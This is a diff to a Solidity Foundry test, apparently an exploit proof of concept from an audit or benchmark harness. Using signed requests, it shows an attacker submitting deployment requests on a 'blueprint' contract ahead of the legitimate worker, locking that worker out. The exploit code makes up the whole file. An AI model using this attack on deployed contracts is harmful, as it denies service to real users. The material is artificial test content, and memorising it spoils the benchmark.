@@ -3,45 +3,58 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_149_L07_r1 is ExhibitHarness {
-    address constant LEGIT_WORKER = address(0xBEEF);
-    address constant USER = address(0xCAFE);
-    address constant ATTACKER = address(0xBAD);
+    uint256 constant PK = 0xA11CE;
+    address victim;
+    address worker = address(0xB0B);
+    address attacker = address(0xBAD);
+    bytes32 pidA;
+    bytes32 pidB;
+    bytes32 reqA;
+    bytes32 reqB;
 
-    function _createRequest(bytes32 pid) internal returns (bytes32 req) {
-        vm.prank(USER);
-        req = blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "server.url");
+    function _createSigned(bytes32 pid, string memory prop, string memory url) private returns (bytes32) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, prop, url);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(PK, digest);
+        bytes memory sig = abi.encodePacked(r, s, v);
+        vm.prank(attacker);
+        return blueprint.createProjectIDAndDeploymentRequestWithSig(pid, prop, url, sig);
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _attacker(ATTACKER);
+        _impact("cond_victim_signature", 1);
+        _impact("cond_front_run", 1);
 
-        // Probe before: legit worker claims a fresh Issued request successfully
-        bytes32 pidA = keccak256("projectA");
-        bytes32 reqA = _createRequest(pidA);
-        vm.prank(LEGIT_WORKER);
+        victim = vm.addr(PK);
+        _attacker(attacker);
+        _victim(victim);
+        _protocol(address(blueprint));
+
+        vm.prank(worker);
+        blueprint.setWorkerPublicKey(hex"1234");
+
+        pidA = keccak256("pidA");
+        pidB = keccak256("pidB");
+        reqA = _createSigned(pidA, "propA", "urlA");
+        reqB = _createSigned(pidB, "propB", "urlB");
+
+        vm.prank(worker);
         bool okBefore = _probe(
-            "legitWorkerClaim",
+            "workerPickup",
             address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (pidA, reqA))
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidA, reqA)
         );
-        assertTrue(okBefore, "legit claim before attack should succeed");
+        assertTrue(okBefore, "before probe failed");
 
-        // Attacker registers a junk worker key and steals a fresh request
-        bytes32 pidB = keccak256("projectB");
-        bytes32 reqB = _createRequest(pidB);
-        vm.startPrank(ATTACKER);
-        blueprint.setWorkerPublicKey(hex"01");
+        vm.prank(attacker);
         blueprint.submitDeploymentRequest(pidB, reqB);
-        vm.stopPrank();
 
-        // Probe after: legit worker can no longer claim that fresh request
-        vm.prank(LEGIT_WORKER);
+        vm.prank(worker);
         bool okAfter = _probe(
-            "legitWorkerClaim",
+            "workerPickup",
             address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (pidB, reqB))
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidB, reqB)
         );
-        assertFalse(okAfter, "legit claim after attack should revert");
+        assertFalse(okAfter, "after probe succeeded - no DoS");
     }
 }
